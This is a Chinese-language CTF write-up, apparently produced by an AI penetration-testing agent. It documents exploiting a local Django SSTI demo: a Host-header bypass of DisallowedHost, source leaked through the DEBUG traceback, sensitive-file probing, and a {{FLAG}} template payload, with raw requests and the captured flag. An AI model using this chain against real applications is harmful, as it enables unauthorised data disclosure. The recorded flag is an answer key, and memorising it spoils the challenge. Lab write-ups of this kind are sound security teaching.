@@ -1,0 +1,306 @@
+# CTF渗透测试报告：Django SSTI漏洞利用获取隐藏Flag
+
+## 1. 概述
+
+### 1.1 目标信息
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32792/ |
+| 任务类型 | CTF渗透测试 - 隐藏Flag提取 |
+| 题目提示 | Check the context |
+| 测试时间 | 2026-12-07 16:12 - 16:46 |
+
+### 1.2 最终结果
+
+```
+flag{fa1d018a-9a02-4ccb-a2d4-98ec79c62603}
+```
+
+### 1.3 漏洞概要
+
+| 字段 | 值 |
+|------|-----|
+| 漏洞类型 | Django Server-Side Template Injection (SSTI) |
+| 辅助条件 | Host Header绕过 DisallowedHost |
+| 严重度 | HIGH |
+| 受影响端点 | GET /greet/?name= |
+| 触发参数 | name (GET query parameter) |
+| 利用Payload | {{FLAG}} |
+| 风险落档 | cybersecurity-risk tool id:776 |
+
+---
+
+## 2. 执行计划与任务树
+
+### 2.1 整体策略
+
+基于五条主轴并行推进：
+
+1. **原始协议级响应捕获与分析** - 完整获取400响应体与响应头
+2. **请求形态矩阵探索** - HTTP方法变换 + Host头绕过 + 路径编码变体
+3. **路径与敏感文件枚举** - CTF常见路由 + 源码泄露路径
+4. **外部链接关联分析** - dpaste.com上下文溯源
+5. **SSTI漏洞利用与Flag提取** - 模板注入载荷验证与上下文变量读取
+
+### 2.2 任务树结构
+
+```
+1. CTF渗透测试获取隐藏Flag
+├── 1-1. 原始协议级响应捕获与分析
+│   ├── 1-1-1. GET请求原始响应体解析
+│   └── 1-1-2. 爬虫日志文件内容提取
+├── 1-2. 请求形态矩阵探索
+│   ├── 1-2-1. HTTP方法变换测试
+│   ├── 1-2-2. Host:localhost突破验证
+│   └── 1-2-3. SSTI输入点探测与利用
+├── 1-3. 路径与敏感文件枚举
+│   ├── 1-3-1. Hint关键字派生路径探测
+│   ├── 1-3-2. CTF常见隐藏路由探测
+│   └── 1-3-3. 源码与配置文件泄露探测
+├── 1-4. 外部链接dpaste.com关联分析
+├── 1-5. Flag提取确认与证据链整理
+├── 1-6. SSTI载荷实际执行与Flag提取
+└── 1-7. 风险落档与最终交付
+```
+
+---
+
+## 3. 执行过程与详细结果
+
+### 3.1 子任务 1-1-1：GET请求原始响应体解析
+
+**执行工具**：do_http_request, grep
+
+**关键发现**：
+
+- `GET http://127.0.0.1:32792/` 返回 HTTP 400 Bad Request
+- 响应体为 Django `DEBUG=True` 错误页（DisallowedHost 异常），体长 58011 字节
+- 响应头包含 `Server: WSGIServer/0.2 CPython/3.9.25`、`X-Content-Type-Options: nosniff`、`Referrer-Policy: same-origin`
+- 无 X-Flag、X-Context、Set-Cookie、Location 自定义头
+
+**5项搜索结论**：
+
+| 搜索模式 | 结果 |
+|----------|------|
+| flag{ 模式 | 未命中 |
+| HTML注释 `<!--` | 未命中 |
+| `<input type="hidden">` | 命中4个（Django debug页pastebin表单字段） |
+| base64编码模式 | 匹配到的均为CSS声明（误报） |
+| URL模式 | 仅dpaste.com引用 |
+
+**核心线索提取**：从Django debug页Settings表发现 `ALLOWED_HOSTS=['0.0.0.0','localhost']`，应用名 `ssti_demo`。这直接指向突破方向：使用 `Host: localhost` 可绕过 DisallowedHost 拒绝。
+
+### 3.2 子任务 1-1-2：爬虫日志文件内容提取
+
+**执行工具**：grep
+
+**结论**：爬虫日志（320字节）与完整响应文件无信息差异。dpaste.com 已确认为 Django debug 页 pastebin 提交表单的隐藏字段 `source=Django Dpaste Agent`，非 CTF 线索。判定为 FAIL（无增量价值）。
+
+### 3.3 子任务 1-2-1：HTTP方法变换测试
+
+**执行工具**：do_http_request
+
+**测试矩阵**：
+
+| HTTP方法 | 状态码 | 响应体 |
+|----------|--------|--------|
+| HEAD | 400 | DisallowedHost debug页 |
+| OPTIONS | 400 | DisallowedHost debug页 |
+| POST(空体) | 400 | DisallowedHost debug页 |
+| POST(JSON `{}`) | 400 | DisallowedHost debug页 |
+
+**结论**：HTTP方法维度 FAIL。Django 中间件在方法路由之前即因 Host header 含端口号拒绝请求。
+
+### 3.4 子任务 1-2-2：Host:localhost突破验证
+
+**执行工具**：bash (Python raw socket), do_http_request, curl
+
+**问题与解决**：
+
+1. `do_http_request` 工具在 URL 模式下设置 Host 头时，错误地将 Host 值解析为连接目标
+2. 切换至 `bash` + `curl` 执行精确 Host 头控制，但所有 Host 变体返回 502 Bad Gateway（存在前置代理层）
+3. 最终方案：Python 原始 socket 直连 127.0.0.1:32792，发送精确构造的 HTTP 请求
+
+**突破结果**：
+
+```http
+GET / HTTP/1.1
+Host: localhost
+Accept: text/html
+
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Content-Length: 425
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <title>SSTI Demo</title>
+</head>
+<body>
+    <h1>SSTI Demo</h1>
+    <form action="/greet/" method="get">
+        <label for="name">Enter your name:</label>
+        <input type="text" id="name" name="name">
+        <button type="submit">Greet</button>
+    </form>
+</body>
+</html>
+```
+
+**SSTI输入点定位**：`GET /greet/?name=<value>`
+
+### 3.5 子任务 1-2-3：SSTI输入点探测与利用
+
+**执行工具**：bash (Python raw socket)
+
+**Step 1 - SSTI确认**：
+
+请求：`GET /greet/?name={{7*7}} HTTP/1.1` + `Host: localhost`
+
+响应：HTTP 500，`TemplateSyntaxError("Could not parse the remainder: '*7' from '7*7'")`
+
+分析：Django模板引擎不支持算术表达式（非Jinja2），但 TemplateSyntaxError 本身证明用户输入被传入模板引擎解析，SSTI存在。
+
+**Step 2 - 源码泄露提取**：
+
+通过 grep 分析 500 调试页 traceback（89KB），发现视图源码 `/app/ssti_demo/views.py`：
+
+```python
+def greet(request):
+    engine = engines['django'].engine
+    template = engine.from_string("<html><body><h1>Hello, "+request.GET.get("name")+"</h1></body></html>")
+    flag = open('/flag.txt').read()
+    context = {
+        'FLAG': flag  # Define and pass the 'my_variable' variable to the template context
+    }
+    return HttpResponse(template.render(context, request))
+```
+
+**决定性发现**：flag 预注入于模板渲染上下文中，变量名为 `FLAG`。hint "Check the context" 精确指向此处。
+
+**Step 3 - Flag提取**：
+
+请求：
+```http
+GET /greet/?name=%7B%7BFLAG%7D%7D HTTP/1.1
+Host: localhost
+Accept: text/html
+Connection: close
+```
+
+响应：
+```http
+HTTP/1.1 200 OK
+Date: Mon, 07 Dec 2026 08:35:35 GMT
+Server: WSGIServer/0.2 CPython/3.9.25
+Content-Type: text/html; charset=utf-8
+X-Frame-Options: DENY
+Content-Length: 84
+X-Content-Type-Options: nosniff
+Referrer-Policy: same-origin
+
+<html><body><h1>Hello, flag{fa1d018a-9a02-4ccb-a2d4-98ec79c62603}</h1></body></html>
+```
+
+### 3.6 子任务 1-3-2：CTF常见隐藏路由探测
+
+**执行工具**：bash (Python raw socket, Host: localhost)
+
+**探测结果**：
+
+| 路径 | 状态码 | 说明 |
+|------|--------|------|
+| /flag | 404 | 不存在 |
+| /flag.txt | 404 | 不存在 |
+| /flag/ | 404 | 不存在 |
+| /hint | 404 | 不存在 |
+| /source | 404 | 不存在 |
+| /api | 404 | 不存在 |
+| /api/flag | 404 | 不存在 |
+| /admin | 301 | Django Admin存在（重定向至/admin/） |
+| /debug | 404 | 不存在 |
+| /internal | 404 | 不存在 |
+| /console | 404 | 不存在 |
+| /status | 404 | 不存在 |
+
+**结论**：路径枚举维度 FAIL，flag 不通过隐藏路由暴露。
+
+### 3.7 子任务 1-3-3：源码与配置文件泄露探测
+
+**执行工具**：bash (Python raw socket, Host: localhost)
+
+**探测结果**：14个路径全部返回 404 Not Found：
+
+`/.git/HEAD`、`/.git/config`、`/.env`、`/robots.txt`、`/sitemap.xml`、`/Dockerfile`、`/docker-compose.yml`、`/.well-known/security.txt`、`/phpinfo.php`、`/server-status`、`/backup.zip`、`/www.zip`、`/web.zip`、`/.svn/entries`
+
+**结论**：源码与配置文件泄露维度 FAIL。
+
+### 3.8 子任务 1-4：外部链接dpaste.com关联分析
+
+**结论**：dpaste.com 为 Django `DEBUG=True` 默认 pastebin 模板的静态域名引用，无具体 paste URL，判定为噪音。
+
+### 3.9 子任务 1-7：风险落档与最终交付
+
+**cybersecurity-risk落档参数**：
+
+| 字段 | 值 |
+|------|-----|
+| target | http://127.0.0.1:32792/greet/ |
+| title | Django SSTI 模板注入读取上下文敏感变量 |
+| type | ssti |
+| severity | high |
+| parameter | name (GET query parameter) |
+| payload | {{FLAG}} |
+
+**输出文件**：`/home/djx/yakit-projects/aispace/5448_session_20261207_a16ea/flag_result.txt`
+
+---
+
+## 4. 攻击链总结
+
+```
+GET / (Host:127.0.0.1:32792) -> 400 DisallowedHost
+    |
+    v
+读取400响应体 -> Django DEBUG=True -> 发现 ALLOWED_HOSTS=['0.0.0.0','localhost']
+    |
+    v
+Python raw socket GET / Host:localhost -> 200 SSTI Demo页面
+    |
+    v
+定位输入点 GET /greet/?name=
+    |
+    v
+注入 {{7*7}} -> 500 TemplateSyntaxError -> 确认Django模板引擎处理用户输入
+    |
+    v
+500 traceback暴露视图源码 -> context = {'FLAG': open('/flag.txt').read()}
+    |
+    v
+注入 {{FLAG}} -> 200 -> flag{fa1d018a-9a02-4ccb-a2d4-98ec79c62603}
+```
+
+---
+
+## 5. 关键证据文件索引
+
+| 文件路径 | 内容 |
+|----------|------|
+| /home/djx/yakit-projects/temp/http-response-2757580905.txt | 完整400响应体（58KB），含Django Settings/META |
+| /home/djx/yakit-projects/temp/2643395182-result.stdout.txt | 500 SSTI调试页traceback（89KB），含视图源码 |
+| /home/djx/yakit-projects/aispace/5448_session_20261207_a16ea/flag_result.txt | 最终交付文件，含完整证据链 |
+| /tmp/resp_200.txt | Host:localhost 200响应原始数据 |
+
+---
+
+## 6. 结论
+
+本次渗透测试成功获取隐藏 flag：`flag{fa1d018a-9a02-4ccb-a2d4-98ec79c62603}`。
+
+漏洞根因为 Django 视图函数将用户 GET 参数直接拼接进 `engine.from_string()` 构造的模板字符串中渲染，未做任何沙箱隔离。视图渲染时向模板上下文注入了包含 flag 文件内容的变量 `FLAG`，攻击者通过 `{{FLAG}}` 即可让模板引擎直接回显该变量值。
+
+题目 hint "Check the context" 精确指向 Django 模板渲染上下文（template context），flag 作为合法模板变量暴露于 context 字典中，无需沙箱逃逸即可直接读取。
+
+所有静态侦查维度（路径枚举、源码泄露、HTTP方法变换、外部链接分析）均已穷尽并排除，最终通过 SSTI 漏洞利用路径完成 flag 提取。风险已通过 cybersecurity-risk 工具落档（HIGH/ssti），完整证据链已写入输出文件。
